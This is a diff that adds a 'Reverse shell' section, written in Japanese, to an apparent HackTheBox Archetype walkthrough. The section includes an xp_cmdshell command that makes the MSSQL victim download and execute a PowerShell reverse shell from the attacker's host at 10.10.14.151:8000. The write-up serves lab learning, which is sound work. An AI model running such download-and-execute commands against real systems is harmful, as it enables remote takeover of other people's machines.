@@ -213,6 +213,22 @@ archetype\sql_svc
 NULL
 ```
 
+## Reverse shell
+
+Attacker側PCにReverseShellファイルを置いておき、
+Victim(HTBマシン)側で下記を実行して、シェルをダウンロード/実行させる。
+
+ReverseShellファイルは、[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)から拝借する。 今回はpowershellを使う。
+```text
+SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.151:8000/rev.ps1") | powershell -noprofile'
+```
+
+
+
+
+
+
+
 
 
 
